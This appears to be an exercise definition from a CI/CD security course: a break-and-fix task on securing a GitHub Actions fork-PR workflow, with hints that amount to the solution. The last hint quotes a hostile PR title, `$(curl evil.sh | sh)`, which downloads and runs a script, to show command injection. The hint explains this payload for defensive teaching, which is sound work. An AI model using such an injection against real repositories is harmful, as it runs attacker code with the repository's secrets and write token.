@@ -1,0 +1,12 @@
+id: cicd-safe-pr-target
+title: Make the fork-PR workflow safe
+track: cicd
+level: senior
+kind: break-and-fix
+exampleApp: true
+editorFiles: [.github/workflows/pr.yml, .github/workflows/pr-comment.yml]
+hints:
+  - "`pull_request_target` runs the workflow from the base branch with the base repo's secrets and a token that can write, even for a fork's PR. Checking out `github.event.pull_request.head.sha` there runs the stranger's code with all of that."
+  - "Split it in two. `pr.yml` runs on `pull_request` with `permissions: {contents: read}`: a fork's PR then gets no secrets and a read-only token. It writes the PR number and the test outcome to files and uploads them with `actions/upload-artifact`."
+  - "`pr-comment.yml` runs `on: workflow_run: {workflows: [PR], types: [completed]}`, from the default branch, with `pull-requests: write` and `actions: read`. It never checks out the PR. `actions/download-artifact` needs `run-id: ${{ github.event.workflow_run.id }}` and `github-token: ${{ github.token }}` to read the other run's artifact."
+  - "The artifact was written by PR code, so check it is a number and a known outcome before you use it. And the title: `env: {TITLE: ${{ github.event.pull_request.title }}}`, then `echo \"$TITLE\"`. Inline, a title like `$(curl evil.sh | sh)` becomes part of the script."
